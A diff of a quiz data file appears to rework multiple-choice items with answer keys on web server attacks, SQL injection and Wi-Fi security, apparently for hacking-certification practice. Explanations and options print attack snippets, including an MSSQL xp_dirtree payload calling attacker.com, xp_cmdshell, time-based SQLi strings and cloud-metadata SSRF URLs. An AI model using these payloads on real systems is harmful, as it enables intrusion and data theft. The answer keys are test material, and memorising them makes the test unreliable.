+     "note": "Removing unneeded ISAPI filters on IIS means less code processes each request, which reduces the ways a web server can be attacked.",
+     "id_options": [
       "To defend against webserver attacks",
       "Using wget to perform banner grabbing on the webserver",
       "Disabling External Entity Resolution (DOCTYPE and DTD processing) in the XML parser",
       "Insecure Deserialization (OWASP A08:2021 - Software and Data Integrity Failures)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Removing unneeded ISAPI filters on IIS means less code processes each request, which reduces the ways a web server can be attacked."
+     ]
     },
     {
      "number": 192,
@@ -16150,14 +17828,20 @@ window.DESCRIPTION_SOURCE = {
       "What would be the purpose of running \"wget 192.168.0.15 -q -S\" against a web server?"
      ],
      "options": [
+      "Using wget to perform a content enumeration of the web server",
+      "Downloading all the contents of the web page locally for further examination",
+      "Flooding the web server with requests to perform a DoS attack",
+      "Using wget to perform banner grabbing on the webserver"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "wget -q -S fetches the page quietly and prints the server response headers, which reveal the web server software and version (banner grabbing).",
+     "id_options": [
       "Insecure Deserialization (OWASP A08:2021 - Software and Data Integrity Failures)",
       "Using wget to perform banner grabbing on the webserver",
       "Keep untrusted data separate from commands and queries",
       "Disabling External Entity Resolution (DOCTYPE and DTD processing) in the XML parser"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "wget -q -S fetches the page quietly and prints the server response headers, which reveal the web server software and version (banner grabbing)."
+     ]
     },
     {
      "number": 193,
@@ -16166,14 +17850,20 @@ window.DESCRIPTION_SOURCE = {
       "What are common files on a web server that can be misconfigured and provide useful Information for a hacker such as verbose error messages?"
      ],
      "options": [
+      "administration.config",
+      "php.ini",
+      "httpd.conf",
+      "idq.dll"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "php.ini is the main configuration file of PHP. Security settings such as expose_php, display_errors and allow_url_include are set there.",
+     "id_options": [
       "Using Components with Known Vulnerabilities",
       "A4 – XML External Entity (XXE)",
       "php.ini",
       "Security Misconfiguration"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "php.ini is the main configuration file of PHP. Security settings such as expose_php, display_errors and allow_url_include are set there."
+     ]
     },
     {
      "number": 194,
@@ -16182,14 +17872,20 @@ window.DESCRIPTION_SOURCE = {
       "Identify the web application attack where the attackers exploit vulnerabilities in dynamically generated web pages to inject client-side script into web pages viewed by other users."
      ],
      "options": [
+      "Cross-Site Scripting (XSS)",
+      "SQL Injection",
+      "LDAP Injection",
+      "Cross-Site Request Forgery"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Cross-Site Scripting (XSS) is a web application attack where the attacker injects malicious client-side scripts (usually JavaScript) into web pages viewed by other users. These scripts are then executed in the context of the victim’s browser, which can lead to various harmful outcomes such as session hijacking, defacement, or redirecting the victim to malicious websites.",
+     "id_options": [
       "Stored XSS",
       "allow_url_include",
       "Cross-Site Scripting (XSS)",
       "A4 – XML External Entity (XXE)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Cross-Site Scripting (XSS) is a web application attack where the attacker injects malicious client-side scripts (usually JavaScript) into web pages viewed by other users. These scripts are then executed in the context of the victim’s browser, which can lead to various harmful outcomes such as session hijacking, defacement, or redirecting the victim to malicious websites."
+     ]
     },
     {
      "number": 195,
@@ -16198,14 +17894,20 @@ window.DESCRIPTION_SOURCE = {
       "Which of the following tools performs comprehensive tests against web servers, including dangerous files and CGIs?"
      ],
      "options": [
+      "Nikto",
+      "Wireshark",
+      "Snort",
+      "Nmap"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Nikto is a web server scanner that performs comprehensive tests against web servers, checking for a wide range of vulnerabilities, including dangerous files, outdated software, and potential misconfigurations. It is specifically designed to test web servers for security issues such as insecure CGI scripts and other common vulnerabilities.",
+     "id_options": [
       "Insecure Deserialization",
       "Nikto",
       "FileVault",
       "allow_url_include"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Nikto is a web server scanner that performs comprehensive tests against web servers, checking for a wide range of vulnerabilities, including dangerous files, outdated software, and potential misconfigurations. It is specifically designed to test web servers for security issues such as insecure CGI scripts and other common vulnerabilities."
+     ]
     },
     {
      "number": 196,
@@ -16214,14 +17916,20 @@ window.DESCRIPTION_SOURCE = {
       "According to the OWASP Top 10 2021, what vulnerability category holds the #1 ranking as the most pervasive risk across web applications?"
      ],
      "options": [
+      "A01:2021 - Broken Access Control",
+      "A02:2021 - Cryptographic Failures",
+      "A03:2021 - Injection",
+      "A05:2021 - Security Misconfiguration"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Broken Access Control occurs when applications do not properly enforce authorization checks. Attackers bypass controls to view unauthorized accounts, access administrative functionalities, modify user profiles (Insecure Direct Object References / IDOR), or elevate privileges.",
+     "id_options": [
       "Unvalidated inputs",
       "HTTP Response Splitting",
       "A01:2021 - Broken Access Control",
       "A8 – insecure deserialization"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Broken Access Control occurs when applications do not properly enforce authorization checks. Attackers bypass controls to view unauthorized accounts, access administrative functionalities, modify user profiles (Insecure Direct Object References / IDOR), or elevate privileges."
+     ]
     },
     {
      "number": 197,
@@ -16230,14 +17938,20 @@ window.DESCRIPTION_SOURCE = {
       "What vulnerability occurs when an application receives a user-supplied URL and makes an outbound backend HTTP request to that URL without validating the destination host?"
      ],
      "options": [
+      "XML External Entity (XXE / OWASP A05:2021)",
+      "Open Redirect (Unvalidated Forwards)",
+      "Server-Side Request Forgery (SSRF / OWASP A10:2021)",
+      "Cross-Site Request Forgery (CSRF / Sea-Surf)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "SSRF forces the backend web server to act as a proxy. Attackers supply internal loopback addresses (e.g., http://127.0.0.1:8080/admin) or cloud metadata endpoints (http://169.254.169.254/latest/meta-data/) to read internal services shielded behind perimeter firewalls.",
+     "id_options": [
       "Information disclosure",
       "Server-Side Request Forgery (SSRF / OWASP A10:2021)",
       "DOM-based XSS",
       "Web Cache Poisoning"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "SSRF forces the backend web server to act as a proxy. Attackers supply internal loopback addresses (e.g., http://127.0.0.1:8080/admin) or cloud metadata endpoints (http://169.254.169.254/latest/meta-data/) to read internal services shielded behind perimeter firewalls."
+     ]
     },
     {
      "number": 198,
@@ -16246,14 +17960,20 @@ window.DESCRIPTION_SOURCE = {
       "What access control flaw occurs when an application exposes a direct reference to an internal database object (e.g., /download?invoice_id=1054) without verifying if the requesting user owns that object?"
      ],
      "options": [
-      "Power2Go 13",
-      "A06: Vulnerable and Outdated Components",
-      "Parameter/form tampering",
+      "Broken Authentication (Session Fixation)",
+      "SQL Injection (SQLi)",
+      "Cross-Site Request Forgery (CSRF)",
       "Insecure Direct Object Reference (IDOR)"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "IDOR is a subcategory of Broken Access Control. By simply modifying the parameter value from 1054 to 1055, an unauthorized attacker views another customer's private financial records because the backend fails to check session ownership against the requested record ID."
+     "note": "IDOR is a subcategory of Broken Access Control. By simply modifying the parameter value from 1054 to 1055, an unauthorized attacker views another customer's private financial records because the backend fails to check session ownership against the requested record ID.",
+     "id_options": [
+      "Power2Go 13",
+      "A06: Vulnerable and Outdated Components",
+      "Parameter/form tampering",
+      "Insecure Direct Object Reference (IDOR)"
+     ]
     },
     {
      "number": 199,
@@ -16262,14 +17982,20 @@ window.DESCRIPTION_SOURCE = {
       "What vulnerability occurs when untrusted serialized binary or JSON objects are reconstructed by an application without prior cryptographic verification, enabling arbitrary code execution?"
      ],
      "options": [
+      "Insecure Deserialization (OWASP A08:2021 - Software and Data Integrity Failures)",
+      "Injection (OWASP A03:2021 - SQL and Command Injection)",
+      "Security Logging and Monitoring Failures (OWASP A09:2021)",
+      "Identification and Authentication Failures (OWASP A07:2021)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Serialization converts in-memory objects into a byte stream for storage or network transport. If an application deserializes untrusted user input (e.g., in Java readObject() or Python pickle), attackers can craft 'gadget chains' that execute arbitrary operating system commands upon reconstruction.",
+     "id_options": [
       "Using wget to perform banner grabbing on the webserver",
       "An application accessed through a web browser or other web client over a network",
       "Disabling External Entity Resolution (DOCTYPE and DTD processing) in the XML parser",
       "Insecure Deserialization (OWASP A08:2021 - Software and Data Integrity Failures)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Serialization converts in-memory objects into a byte stream for storage or network transport. If an application deserializes untrusted user input (e.g., in Java readObject() or Python pickle), attackers can craft 'gadget chains' that execute arbitrary operating system commands upon reconstruction."
+     ]
     },
     {
      "number": 200,
@@ -16278,14 +18004,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of Cross-Site Scripting (XSS) occurs when malicious JavaScript is permanently saved into a database (e.g., in a forum comment) and executed in the browser of every user who views that page?"
      ],
      "options": [
+      "Reflected XSS (Non-Persistent XSS)",
+      "DOM-based XSS (Client-Side XSS)",
+      "Stored XSS (Persistent XSS)",
+      "Blind Reflected XSS (URL-Only XSS)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "In Stored XSS, the payload resides permanently on the target server's database or message board. Whenever legitimate users browse to the infected thread, the server renders the unescaped script, automatically executing the payload to steal session cookies or perform actions on their behalf.",
+     "id_options": [
       "A6 – Security misconfiguration",
       "Stored XSS (Persistent XSS)",
       "A01:2021 - Broken Access Control",
       "FileVault"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "In Stored XSS, the payload resides permanently on the target server's database or message board. Whenever legitimate users browse to the infected thread, the server renders the unescaped script, automatically executing the payload to steal session cookies or perform actions on their behalf."
+     ]
     },
     {
      "number": 201,
@@ -16294,14 +18026,20 @@ window.DESCRIPTION_SOURCE = {
       "What cookie attribute prevents client-side JavaScript (including XSS payloads) from reading session cookies via document.cookie?"
      ],
      "options": [
+      "SameSite Flag",
+      "Domain Attribute",
+      "HttpOnly Flag",
+      "Secure Flag"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "When a web server sets Set-Cookie: sessionid=xyz; HttpOnly; Secure, modern web browsers strictly prohibit client-side scripts from reading that cookie. Even if an attacker successfully executes an XSS payload, they cannot directly exfiltrate the session token via JavaScript.",
+     "id_options": [
       "Unvalidated inputs",
       "HttpOnly Flag",
       "Using Components with Known Vulnerabilities",
       "DOM-based XSS"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "When a web server sets Set-Cookie: sessionid=xyz; HttpOnly; Secure, modern web browsers strictly prohibit client-side scripts from reading that cookie. Even if an attacker successfully executes an XSS payload, they cannot directly exfiltrate the session token via JavaScript."
+     ]
     },
     {
      "number": 202,
@@ -16310,14 +18048,20 @@ window.DESCRIPTION_SOURCE = {
       "What attack forces an authenticated victim's browser to execute unwanted administrative actions (such as changing an email or transferring funds) on a trusted web application?"
      ],
      "options": [
-      "Burp Suite",
-      "A3 – Sensitive data exposure",
-      "A10 – insufficient logging and monitoring",
+      "Cross-Site Scripting (XSS / Script Injection)",
+      "Clickjacking (UI Redressing)",
+      "Server-Side Request Forgery (SSRF)",
       "Cross-Site Request Forgery (CSRF / Sea-Surf)"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "CSRF exploits the trust a web application places in a user's browser. Because browsers automatically append session cookies to cross-origin requests, tricking an authenticated victim into visiting a malicious site executing an auto-submitting form silently triggers the target application's action."
+     "note": "CSRF exploits the trust a web application places in a user's browser. Because browsers automatically append session cookies to cross-origin requests, tricking an authenticated victim into visiting a malicious site executing an auto-submitting form silently triggers the target application's action.",
+     "id_options": [
+      "Burp Suite",
+      "A3 – Sensitive data exposure",
+      "A10 – insufficient logging and monitoring",
+      "Cross-Site Request Forgery (CSRF / Sea-Surf)"
+     ]
     },
     {
      "number": 203,
@@ -16326,14 +18070,20 @@ window.DESCRIPTION_SOURCE = {
       "What cookie attribute introduced in modern browsers prevents CSRF attacks by restricting cookies from being sent on cross-site requests?"
      ],
      "options": [
+      "SameSite Attribute (SameSite=Strict or SameSite=Lax)",
+      "HttpOnly Attribute (HttpOnly)",
+      "Path Attribute (Path=/)",
+      "Secure Attribute (Secure)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "SameSite=Strict completely blocks the browser from sending the cookie with any cross-site request (e.g., clicking an external link). SameSite=Lax allows cookies on top-level GET navigations while blocking them on cross-site POST requests, neutralizing standard CSRF form submissions.",
+     "id_options": [
       "A06: Vulnerable and Outdated Components",
       "SameSite Attribute (SameSite=Strict or SameSite=Lax)",
       "Synchronizer Token Pattern (Anti-CSRF Tokens)",
       "Improper error handling"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "SameSite=Strict completely blocks the browser from sending the cookie with any cross-site request (e.g., clicking an external link). SameSite=Lax allows cookies on top-level GET navigations while blocking them on cross-site POST requests, neutralizing standard CSRF form submissions."
+     ]
     },
     {
      "number": 204,
@@ -17392,14 +19142,20 @@ window.DESCRIPTION_SOURCE = {
       "What primary software development control completely prevents SQL Injection vulnerabilities by separating SQL command code from user-supplied data?"
      ],
      "options": [
-      "Blind or inferential SQL injection",
-      "xp_cmdshell",
-      "Out-of-band SQL injection",
+      "Stored Procedures with Dynamic SQL",
+      "Client-Side Input Validation",
+      "Database Encryption at Rest",
       "Parameterized Queries / Prepared Statements"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Parameterized queries ensure the database engine compiles SQL code structure first and treats user parameters strictly as literal data values."
+     "note": "Parameterized queries ensure the database engine compiles SQL code structure first and treats user parameters strictly as literal data values.",
+     "id_options": [
+      "Blind or inferential SQL injection",
+      "xp_cmdshell",
+      "Out-of-band SQL injection",
+      "Parameterized Queries / Prepared Statements"
+     ]
     },
     {
      "number": 275,
@@ -17408,14 +19164,20 @@ window.DESCRIPTION_SOURCE = {
       "What SQL syntax clause is used by penetration testers to iteratively determine the exact number of columns returned by a vulnerable SELECT query?"
      ],
      "options": [
+      "HAVING COUNT",
+      "LIMIT OFFSET",
+      "GROUP SIZE",
+      "ORDER BY"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Penetration testers increment ORDER BY 1, ORDER BY 2, etc. until a database error occurs, establishing the column count required for a UNION SELECT payload.",
+     "id_options": [
       "ORDER BY",
       "information_schema.tables",
       "Error-based SQL injection",
       "Piggybacked query"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Penetration testers increment ORDER BY 1, ORDER BY 2, etc. until a database error occurs, establishing the column count required for a UNION SELECT payload."
+     ]
     },
     {
      "number": 276,
@@ -17424,14 +19186,20 @@ window.DESCRIPTION_SOURCE = {
       "What system database metadata table in MySQL and PostgreSQL contains lists of all table names within the current database instance?"
      ],
      "options": [
+      "mysql.user",
+      "information_schema.processlist",
+      "sys.version",
+      "information_schema.tables"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "information_schema.tables stores metadata including all table names in ANSI SQL compliant databases (MySQL, PostgreSQL).",
+     "id_options": [
       "information_schema.tables",
       "DSSS",
       "Error-based SQL injection",
       "Boolean-based Blind SQL Injection"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "information_schema.tables stores metadata including all table names in ANSI SQL compliant databases (MySQL, PostgreSQL)."
+     ]
     },
     {
      "number": 277,
@@ -17440,14 +19208,20 @@ window.DESCRIPTION_SOURCE = {
       "What function in Microsoft SQL Server can be abused by attackers with DBA access to execute arbitrary Windows OS shell commands (EXEC master..xp_cmdshell 'whoami')?"
      ],
      "options": [
+      "xp_dirtree",
+      "sp_help",
+      "xp_regread",
+      "xp_cmdshell"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "xp_cmdshell is an extended stored procedure in MSSQL that executes command-shell strings on the Windows operating system.",
+     "id_options": [
       "Parameterized Queries / Prepared Statements",
       "Out-of-band SQL injection",
       "xp_cmdshell",
       "BBQSQL"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "xp_cmdshell is an extended stored procedure in MSSQL that executes command-shell strings on the Windows operating system."
+     ]
     },
     {
      "number": 278,
@@ -17456,14 +19230,20 @@ window.DESCRIPTION_SOURCE = {
       "What payload syntax in Microsoft SQL Server triggers an Out-of-Band (OOB) DNS or SMB request to an attacker-controlled server (attacker.com)?"
      ],
      "options": [
+      "EXEC master..xp_dirtree '\\\\attacker.com\\share'",
+      "SELECT LOAD_FILE('/etc/passwd')",
+      "SELECT SLEEP(10) FROM master",
+      "EXEC master..xp_cmdshell 'ver'"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "xp_dirtree forces MSSQL to resolve UNC paths (\\\\attacker.com\\share), generating outbound DNS and NTLM SMB authentication traffic to the attacker.",
+     "id_options": [
       "Blind or inferential SQL injection",
       "BBQSQL",
       "Parameterized Queries / Prepared Statements",
       "EXEC master..xp_dirtree '\\\\attacker.com\\share'"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "xp_dirtree forces MSSQL to resolve UNC paths (\\\\attacker.com\\share), generating outbound DNS and NTLM SMB authentication traffic to the attacker."
+     ]
     },
     {
      "number": 279,
@@ -17472,14 +19252,20 @@ window.DESCRIPTION_SOURCE = {
       "Which database system view in Oracle Database discloses version and patch information (SELECT banner FROM v$version)?"
      ],
      "options": [
+      "sys.version_info",
+      "@@version",
+      "v$database_users",
+      "v$version"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "v$version is the system view in Oracle Database containing version string banners.",
+     "id_options": [
       "Tautology",
       "Time-based blind SQL injection",
       "v$version",
       "WAITFOR DELAY"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "v$version is the system view in Oracle Database containing version string banners."
+     ]
     },
     {
      "number": 280,
@@ -17488,14 +19274,20 @@ window.DESCRIPTION_SOURCE = {
       "What defensive database configuration standard mitigates the impact of a successful SQL injection vulnerability by ensuring the web application cannot modify or drop system tables?"
      ],
      "options": [
+      "Database Principle of Least Privilege (Restricted Service Accounts)",
+      "Database Transparent Data Encryption (Encryption at Rest)",
+      "Database Replication to a Standby Server",
+      "Database Connection Pooling with a Shared DBA Account"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Running web applications under low-privilege DB service accounts prevents attackers from dropping tables or executing OS commands even if SQLi exists.",
+     "id_options": [
       "The attacker must infer information through application responses rather than directly receiving query results",
       "Database Principle of Least Privilege (Restricted Service Accounts)",
       "In-band uses the same communication channel, while out-of-band uses a separate channel",
       "An attack that inserts malicious SQL statements into application inputs to manipulate database queries"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Running web applications under low-privilege DB service accounts prevents attackers from dropping tables or executing OS commands even if SQLi exists."
+     ]
     },
     {
      "number": 281,
@@ -17504,14 +19296,20 @@ window.DESCRIPTION_SOURCE = {
       "What Blind SQL injection tool specifically focuses on optimizing and automating blind SQL injection exploitation using binary search algorithms?"
      ],
      "options": [
+      "Havij",
+      "BBQSQL",
+      "SQLninja",
+      "jSQL"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "BBQSQL is a blind SQL injection exploitation framework designed to speed up data exfiltration using customizable search logic.",
+     "id_options": [
       "Database-backed web applications",
       "Blind SQL injection",
       "BBQSQL",
       "v$version"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "BBQSQL is a blind SQL injection exploitation framework designed to speed up data exfiltration using customizable search logic."
+     ]
     },
     {
      "number": 282,
@@ -17520,14 +19318,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of SQL Injection allows an attacker to extract database contents directly in the web application's visible response using the UNION operator?"
      ],
      "options": [
+      "Error-based Blind SQL Injection",
+      "In-Band UNION-based SQL Injection",
+      "Time-based Blind SQL Injection",
+      "Out-of-Band SQL Injection"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "UNION-based SQLi requires two conditions: 1) The injected query must return the exact same number of columns as the original query, and 2) The data types in the corresponding columns must be compatible. Once matched, the database combines the original results with the attacker's SELECT statement.",
+     "id_options": [
       "In-Band UNION-based SQL Injection",
       "BBQSQL",
       "SQL injection testing",
       "WAITFOR DELAY"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "UNION-based SQLi requires two conditions: 1) The injected query must return the exact same number of columns as the original query, and 2) The data types in the corresponding columns must be compatible. Once matched, the database combines the original results with the attacker's SELECT statement."
+     ]
     },
     {
      "number": 283,
@@ -17536,14 +19340,20 @@ window.DESCRIPTION_SOURCE = {
       "When a web application shows no database error messages and no data reflections, what Blind SQL Injection technique extracts data character-by-character based on whether the web page renders differently for True vs False conditions?"
      ],
      "options": [
+      "UNION-based SQL Injection",
+      "Boolean-based Blind SQL Injection",
+      "Time-based Blind SQL Injection",
+      "Error-based SQL Injection"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The attacker appends conditional statements (e.g., ' AND substring(username,1,1)='a'--). If the condition is True, the page loads normally; if False, the page returns a different message or missing element. Repeating this test allows an attacker to enumerate entire databases.",
+     "id_options": [
       "sqlmap",
       "Boolean-based Blind SQL Injection",
       "EXEC master..xp_dirtree '\\\\attacker.com\\share'",
       "Burp Suite"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The attacker appends conditional statements (e.g., ' AND substring(username,1,1)='a'--). If the condition is True, the page loads normally; if False, the page returns a different message or missing element. Repeating this test allows an attacker to enumerate entire databases."
+     ]
     },
     {
      "number": 284,
@@ -17552,14 +19362,20 @@ window.DESCRIPTION_SOURCE = {
       "What Blind SQL Injection technique is used when an application gives identical responses for both True and False conditions, relying on database pause commands to infer information?"
      ],
      "options": [
+      "Time-based Blind SQL Injection (e.g., WAITFOR DELAY or sleep())",
+      "UNION-based SQL Injection (e.g., UNION SELECT NULL)",
+      "Boolean-based Blind SQL Injection (e.g., AND 1=1 or AND 1=2)",
+      "Error-based SQL Injection (e.g., extractvalue())"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "The attacker injects SQL functions that instruct the database engine to sleep for a designated duration if a condition is met (e.g., ' IF (1=1) WAITFOR DELAY '0:0:5'--). If the HTTP response takes 5 seconds longer to return, the attacker confirms the condition was True.",
+     "id_options": [
       "An attack that inserts malicious SQL statements into application inputs to manipulate database queries",
       "Time-based Blind SQL Injection (e.g., WAITFOR DELAY or sleep())",
       "Database Principle of Least Privilege (Restricted Service Accounts)",
       "The attacker must infer information through application responses rather than directly receiving query results"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The attacker injects SQL functions that instruct the database engine to sleep for a designated duration if a condition is met (e.g., ' IF (1=1) WAITFOR DELAY '0:0:5'--). If the HTTP response takes 5 seconds longer to return, the attacker confirms the condition was True."
+     ]
     },
     {
      "number": 285,
@@ -17568,14 +19384,20 @@ window.DESCRIPTION_SOURCE = {
       "What open-source penetration testing tool automates the detection and exploitation of SQL injection flaws and takeover of database servers?"
      ],
      "options": [
+      "WPScan (wpscan --url http://target)",
+      "sqlmap (sqlmap -u \"http://target/page.php?id=1\" --dbs)",
+      "Hydra (hydra -l admin -P list.txt target)",
+      "Nikto (nikto -h http://target)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "sqlmap automates all five SQL injection techniques (Boolean blind, Time blind, Error-based, UNION query, and Out-of-band). It can enumerate databases, dump password hashes, crack them with dictionary attacks, and spawn an OS shell (--os-shell).",
+     "id_options": [
       "sqlmap (sqlmap -u \"http://target/page.php?id=1\" --dbs)",
       "Parameterized Queries / Prepared Statements",
       "Database-backed web applications",
       "End-of-line comment"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "sqlmap automates all five SQL injection techniques (Boolean blind, Time blind, Error-based, UNION query, and Out-of-band). It can enumerate databases, dump password hashes, crack them with dictionary attacks, and spawn an OS shell (--os-shell)."
+     ]
     },
     {
      "number": 286,
@@ -17584,14 +19406,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the single most effective coding practice to completely prevent SQL Injection vulnerabilities across all relational databases?"
      ],
      "options": [
+      "Parameterized Queries / Prepared Statements",
+      "Blacklisting SQL Keywords",
+      "Client-Side JavaScript Validation",
+      "Hiding Database Error Messages"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Prepared statements pre-compile the SQL query structure on the database engine before inserting user parameters. The database treats user input strictly as literal data variables, never as executable SQL commands, completely neutralizing injection attempts regardless of quotes or special characters.",
+     "id_options": [
       "v$version",
       "Error-based SQL injection",
       "Out-of-band SQL injection",
       "Parameterized Queries / Prepared Statements"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Prepared statements pre-compile the SQL query structure on the database engine before inserting user parameters. The database treats user input strictly as literal data variables, never as executable SQL commands, completely neutralizing injection attempts regardless of quotes or special characters."
+     ]
     },
     {
      "number": 287,
@@ -19217,14 +21045,20 @@ window.DESCRIPTION_SOURCE = {
       "What enterprise wireless authentication model uses an 802.1X RADIUS server and mandates dual-side X.509 digital certificates for both server and client verification?"
      ],
      "options": [
+      "WPA2-Personal with Pre-Shared Key",
+      "WPA2-Enterprise with PEAP-MSCHAPv2",
+      "WPA3-Personal with SAE",
+      "WPA2-Enterprise with EAP-TLS"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "EAP-TLS provides highest enterprise security requiring mutual authentication using X.509 certificates.",
+     "id_options": [
       "Global System for Mobile Communications (GSM)",
       "802.11i",
       "WPA2-Enterprise with EAP-TLS",
       "Rogue Access Point"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "EAP-TLS provides highest enterprise security requiring mutual authentication using X.509 certificates."
+     ]
     },
     {
      "number": 69,
@@ -19233,14 +21067,20 @@ window.DESCRIPTION_SOURCE = {
       "What command-line tool in Linux is used to toggle a wireless interface into Monitor Mode (RFMON) for packet capture?"
      ],
      "options": [
+      "airmon-ng start wlan0",
+      "airodump-ng wlan0",
+      "iwlist wlan0 scan",
+      "ifconfig wlan0 up"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "airmon-ng start wlan0 enables monitor mode on wireless NICs.",
+     "id_options": [
       "Lightweight EAP (LEAP)",
       "airmon-ng start wlan0",
       "802.11ah",
       "802.11n"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "airmon-ng start wlan0 enables monitor mode on wireless NICs."
+     ]
     },
     {
      "number": 70,
@@ -19249,14 +21089,20 @@ window.DESCRIPTION_SOURCE = {
       "What is an Unauthorized Access Point connected to an enterprise corporate Ethernet network without IT approval called?"
      ],
      "options": [
+      "Misconfigured Station",
+      "Wireless Bridge Client",
+      "Rogue Access Point",
+      "Evil Twin Honeypot Switch"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "A Rogue AP is any unauthorized wireless AP connected directly to a secured LAN switch port.",
+     "id_options": [
       "802.11ad",
       "Rogue Access Point",
       "Client Isolation / Wireless Station Isolation",
       "802.11n"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "A Rogue AP is any unauthorized wireless AP connected directly to a secured LAN switch port."
+     ]
     },
     {
      "number": 71,
@@ -19265,14 +21111,20 @@ window.DESCRIPTION_SOURCE = {
       "What tool is a passive 802.11 wireless network sniffer and Wireless Intrusion Detection System (WIDS) that operates without transmitting any packets?"
      ],
      "options": [
+      "Airgeddon",
+      "Kismet",
+      "Aireplay-ng",
+      "Reaver"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Kismet is a passive 802.11 wireless network detector and packet sniffer that operates quietly without broadcasting.",
+     "id_options": [
       "Kismet",
       "Service Set Identifier (SSID)",
       "Bandwidth",
       "802.15.1 (Bluetooth)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Kismet is a passive 802.11 wireless network detector and packet sniffer that operates quietly without broadcasting."
+     ]
     },
     {
      "number": 72,
@@ -19281,14 +21133,20 @@ window.DESCRIPTION_SOURCE = {
       "What Wi-Fi frequency band provides highest data rates and lowest interference across 6 GHz spectrum channels as introduced in Wi-Fi 6E?"
      ],
      "options": [
+      "2.4 GHz Band",
+      "5 GHz Band",
+      "900 MHz Band",
+      "6 GHz Band"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Wi-Fi 6E expands Wi-Fi 6 into the 6 GHz spectrum, providing high bandwidth and low latency.",
+     "id_options": [
       "Industrial, Scientific, and Medical (ISM) Band",
       "6 GHz Band",
       "Client Isolation / Wireless Station Isolation",
       "Extension to a Wired Network"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Wi-Fi 6E expands Wi-Fi 6 into the 6 GHz spectrum, providing high bandwidth and low latency."
+     ]
     },
     {
      "number": 73,
@@ -19297,14 +21155,20 @@ window.DESCRIPTION_SOURCE = {
       "What encryption cipher algorithm is used in modern WPA2-CCMP wireless security?"
      ],
      "options": [
+      "AES (Advanced Encryption Standard)",
+      "Blowfish",
+      "3DES",
+      "RC4"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "WPA2-CCMP uses AES in Counter Mode with CBC-MAC (CCMP) for confidentiality and integrity.",
+     "id_options": [
       "Rogue Access Point",
       "Orthogonal Frequency-Division Multiple Access (OFDMA)",
       "KRACK (Key Reinstallation Attack)",
       "AES (Advanced Encryption Standard)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "WPA2-CCMP uses AES in Counter Mode with CBC-MAC (CCMP) for confidentiality and integrity."
+     ]
     },
     {
      "number": 74,
@@ -19313,14 +21177,20 @@ window.DESCRIPTION_SOURCE = {
       "What attack vector leverages forced nonce reuse in the WPA2 4-Way Handshake to decrypt wireless packets transmitted by a client?"
      ],
      "options": [
+      "PMKID Dictionary Attack",
+      "KRACK (Key Reinstallation Attack)",
+      "WPS Pixie Dust Attack",
+      "Evil Twin Attack"
+     ],
+     "correct_index": 1,
+     "origin": "description",
